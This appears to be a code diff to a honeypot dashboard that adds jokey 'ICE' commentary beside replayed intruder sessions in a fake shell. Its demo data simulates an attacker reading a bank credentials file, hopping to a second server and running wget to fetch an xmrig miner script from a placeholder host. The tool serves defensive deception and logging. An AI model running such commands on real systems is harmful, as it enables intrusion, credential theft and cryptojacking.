@@ -478,6 +478,8 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .term .p{color:var(--red)}.term .o{color:var(--code)}.term .c{color:var(--yellow)}
 .term .cur{color:var(--yellow);animation:blink 1s steps(1) infinite}
 .term .ocut,.dterm .ocut{color:var(--yellow)}
+/* what the dashboard says about a command: never sent to the shell */
+.term .ice,.dterm .ice{color:var(--accent);font-weight:700}
 .dterm .p{color:var(--red)}.dterm .c{color:var(--yellow)}
 .more{all:unset;cursor:pointer;color:var(--accent);text-decoration:underline;text-underline-offset:3px}
 @keyframes blink{50%{opacity:0}}
@@ -852,7 +854,9 @@ option{background:var(--tile);color:var(--ink)}
   <fieldset><legend>Fake shell output</legend>
     <p class="help" style="margin-top:0">How much of a command's output is kept for the live view, the dossier and the replay. Anything beyond this is dropped and marked as cut.</p>
     <div class="row2"><label for="s_OUT_MAX">Bytes kept per command</label><input type="number" min="1024" max="1048576" id="s_OUT_MAX" data-k="OUT_MAX">
-    <label for="s_SESSION_OUT_MAX">Bytes kept per session</label><input type="number" min="4096" max="8388608" id="s_SESSION_OUT_MAX" data-k="SESSION_OUT_MAX"></div>
+    <label for="s_SESSION_OUT_MAX">Bytes kept per session</label><input type="number" min="4096" max="8388608" id="s_SESSION_OUT_MAX" data-k="SESSION_OUT_MAX">
+    <label for="s_ICE_COMMENTS">ICE comments on what they type</label><input type="checkbox" id="s_ICE_COMMENTS" data-k="ICE_COMMENTS"></div>
+    <p class="help">The comments are for you only: the bots never see them.</p>
   </fieldset>
   <fieldset><legend>Public page</legend>
     <div class="row2"><label for="s_PUBLIC_PAGE">Anonymized page at /atlas-ice/public/</label><input type="checkbox" id="s_PUBLIC_PAGE" data-k="PUBLIC_PAGE"></div>
@@ -1219,7 +1223,7 @@ const onEvent=(e,count)=>{
 /* ---------- replay shell ---------- */
 // where a command was typed: the first fake server, or user@host on the second
 const promptOf=h=>h?h+(h.startsWith('root@')?':~# ':':~$ '):'root@backup-office:~# ';
-const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'ps aux',out:'USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot           1  0.0  0.0 169456 13240 ?        Ss   Nov02   0:12 /sbin/init\nroot         412  0.0  0.0  72344  6100 ?        Ss   Nov02   0:03 /usr/sbin/sshd -D\nroot         558  0.2  0.9 4023124 61720 ?      Ssl  Nov02  11:40 /usr/bin/dockerd\nroot         601  0.1  0.6 2210312 42988 ?      Ssl  Nov02   7:12 /usr/bin/containerd\nroot         890  0.0  0.0  18104  3420 ?        Ss   Nov02   0:01 /usr/sbin/cron -f\nroot        1034  0.0  0.3  98652 24744 ?        Ssl  Nov02   0:44 /usr/lib/postgresql/15/bin/postgres\nroot        1201  0.4  1.2 1888300 81230 ?      Ssl  Nov02  19:02 /usr/bin/qdrant\nroot        1440  0.0  0.0  44716  5210 ?        Ss   Nov02   0:00 /usr/sbin/nginx -g daemon off;\nroot        1502  0.0  0.1  88220 11840 ?        Sl   Nov02   0:11 nvidia-persistenced --persistence-mode\nollama      2088  0.6  3.4 7102112 229984 ?     Ssl  Nov02  42:17 /usr/local/bin/ollama serve\nroot        3355  0.0  0.0  21412  4372 ?        Ss   08:14   0:00 sshd: admin [priv]\nadmin       3411  0.0  0.0  22640  5512 ?        S    08:14   0:00 sshd: admin@pts/2\nadmin       3412  0.0  0.0  10212  4988 pts/2    Ss   08:14   0:00 -bash\nroot        3990  0.0  0.0  21412  4336 ?        Ss   09:41   0:00 sshd: unknown [priv]\nroot        3991  0.0  0.0   8256  1244 ?        S    09:41   0:00 sshd: [net]'},{cmd:'cat /srv/invoices/bank_credentials.txt',out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'ssh backup@10.20.0.12',out:'Last login: Tue Dec 22 03:00:02 2026 from 10.20.4.15'},{host:'backup@nas-01',cmd:'ls /backup/keys',out:'README.txt  offline-2025.gpg  offline-2026.gpg  vault-01.pub'},{host:'backup@nas-01',cmd:'exit',out:'logout\nConnection to 10.20.0.12 closed.'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
+const DEMO_REPLAY=[{cmd:'uname -a',ice:"small talk. nobody ever asks how the server is feeling.",out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',ice:"customer data. the customers are imaginary too.",out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'ps aux',ice:"roll call. everyone here is an actor.",out:'USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot           1  0.0  0.0 169456 13240 ?        Ss   Nov02   0:12 /sbin/init\nroot         412  0.0  0.0  72344  6100 ?        Ss   Nov02   0:03 /usr/sbin/sshd -D\nroot         558  0.2  0.9 4023124 61720 ?      Ssl  Nov02  11:40 /usr/bin/dockerd\nroot         601  0.1  0.6 2210312 42988 ?      Ssl  Nov02   7:12 /usr/bin/containerd\nroot         890  0.0  0.0  18104  3420 ?        Ss   Nov02   0:01 /usr/sbin/cron -f\nroot        1034  0.0  0.3  98652 24744 ?        Ssl  Nov02   0:44 /usr/lib/postgresql/15/bin/postgres\nroot        1201  0.4  1.2 1888300 81230 ?      Ssl  Nov02  19:02 /usr/bin/qdrant\nroot        1440  0.0  0.0  44716  5210 ?        Ss   Nov02   0:00 /usr/sbin/nginx -g daemon off;\nroot        1502  0.0  0.1  88220 11840 ?        Sl   Nov02   0:11 nvidia-persistenced --persistence-mode\nollama      2088  0.6  3.4 7102112 229984 ?     Ssl  Nov02  42:17 /usr/local/bin/ollama serve\nroot        3355  0.0  0.0  21412  4372 ?        Ss   08:14   0:00 sshd: admin [priv]\nadmin       3411  0.0  0.0  22640  5512 ?        S    08:14   0:00 sshd: admin@pts/2\nadmin       3412  0.0  0.0  10212  4988 pts/2    Ss   08:14   0:00 -bash\nroot        3990  0.0  0.0  21412  4336 ?        Ss   09:41   0:00 sshd: unknown [priv]\nroot        3991  0.0  0.0   8256  1244 ?        S    09:41   0:00 sshd: [net]'},{cmd:'cat /srv/invoices/bank_credentials.txt',ice:"it is robbing people who don't exist.",out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'ssh backup@10.20.0.12',ice:"it found a second server. that one is ours too.",out:'Last login: Tue Dec 22 03:00:02 2026 from 10.20.4.15'},{host:'backup@nas-01',cmd:'ls /backup/keys',out:'README.txt  offline-2025.gpg  offline-2026.gpg  vault-01.pub'},{host:'backup@nas-01',cmd:'exit',out:'logout\nConnection to 10.20.0.12 closed.'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',ice:"mining coins on a CPU made of text.",out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
 let replay=DEMO_REPLAY,replayIp='',gen=0;
 const term=$('term');
 // new lines keep the shell at the bottom, unless the reader scrolled up to read
@@ -1231,7 +1235,7 @@ const play=async()=>{
   const my=++gen;
   if(!replay.length){term.textContent='';term.append(span('p','root@backup-office:~# '),span('cur','█'));return}
   if(STILL){ // reduced motion: the last session appears already written
-    term.textContent='';replay.forEach((c,i)=>{term.append(span('p',promptOf(c.host)),span('c',c.cmd+'\n'),outNode('r:'+i,c.out,c.trunc))});
+    term.textContent='';replay.forEach((c,i)=>{term.append(span('p',promptOf(c.host)),span('c',c.cmd+'\n'),outNode('r:'+i,c.out,c.trunc),iceNode(c))});
     term.scrollTop=term.scrollHeight;return}
   for(;;){
     term.innerHTML='';term._follow=true;
@@ -1245,6 +1249,8 @@ const play=async()=>{
       if(p.rest){const w=document.createElement('span');w.className='o';
         if(EXPAND.has('r:'+i))outFill(w,p.rest,c.trunc);else outRest(w,'r:'+i,p.rest,c.trunc,p.nl);
         term.append(w);toEnd()}
+      if(c.ice){await wait(350);const s=span('ice','');term.append(s);
+        for(const ch of iceText(c)){if(my!==gen)return;s.textContent+=ch;await wait(18)}toEnd()}
       await wait(500);
     }
     await wait(4000);if(my!==gen)return;
@@ -1269,6 +1275,9 @@ const outParts=out=>{
   if(out.length>OUT_CHARS)return{head:out.slice(0,OUT_CHARS)+'\n',rest:out.slice(OUT_CHARS)+'\n',nl:0};
   return{head:out+'\n',rest:'',nl:0};
 };
+// ICE's comment on a command, written by the brain (quips.go)
+const iceText=c=>c.ice?'  ICE> '+c.ice+'\n':'';
+const iceNode=c=>c.ice?span('ice',iceText(c)):'';
 const ocutMark=()=>{const c=document.createElement('span');c.className='ocut';c.textContent='[output cut — rest not kept]\n';return c};
 const outFill=(w,rest,trunc)=>{w.textContent=rest;if(trunc)w.append(ocutMark())};
 const outRest=(w,key,rest,trunc,nl)=>{
@@ -1322,7 +1331,7 @@ const drawLive=()=>{
   const cur=LIVES.find(x=>x.id===SEL);term.textContent='';
   const PR=h=>cur.proto==='telnet'?'router# ':promptOf(h);
   if(cur.total&&cur.total>cur.cmds.length)term.append(span('ocut',`(${cur.total-cur.cmds.length} earlier commands not kept)\n`));
-  cur.cmds.forEach((c,i)=>{term.append(span('p',PR(c.host)),span('c',c.cmd+'\n'),outNode(SEL+':'+i,c.out,c.trunc))});
+  cur.cmds.forEach((c,i)=>{term.append(span('p',PR(c.host)),span('c',c.cmd+'\n'),outNode(SEL+':'+i,c.out,c.trunc),iceNode(c))});
   if(!cur.oneOff)term.append(span('p',PR(cur.at)),span('cur','█'));
   toEnd();
 };
@@ -2001,7 +2010,7 @@ const drawDossier=d=>{
   if(tr.length){ // the recorded session beats the bare command list: same look, full output
     const dt=$('dosTerm');dt.textContent='';
     for(const p of (d.passwords||[])){dt.append(span('pw',`login ${p}`),document.createTextNode('\n'))}
-    tr.forEach((c,i)=>{dt.append(span('p','root@backup-office:~# '),span('c',c.cmd+'\n'),outNode('dos:'+d.ip+':'+i,c.out,c.trunc))});
+    tr.forEach((c,i)=>{dt.append(span('p','root@backup-office:~# '),span('c',c.cmd+'\n'),outNode('dos:'+d.ip+':'+i,c.out,c.trunc),iceNode(c))});
   }
 };
 /* ---------- settings ---------- */
